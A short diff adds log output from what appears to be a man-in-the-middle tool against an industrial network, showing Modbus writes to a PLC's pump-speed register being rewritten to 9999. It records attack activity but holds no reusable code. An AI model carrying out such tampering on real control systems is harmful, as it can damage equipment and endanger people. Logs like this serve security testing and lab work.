@@ -1,0 +1,6 @@
+[*] MITM on eth0: PLC 10.10.1.10 <-> GW 10.10.1.2  mode=tamper
+    PLC 10.10.1.10=ea:91:51:50:0c:c1  GW 10.10.1.2=6a:e0:75:02:be:32  HMI 10.10.1.5=32:c8:95:f5:72:2d
+  [TAMPER] pump speed (FC6) HR10: 68 -> 9999
+  [TAMPER] pump speed (FC6) HR10: 9999 -> 9999
+  [TAMPER] pump speed (FC6) HR10: 86 -> 9999
+  [TAMPER] pump speed (FC6) HR10: 9999 -> 9999
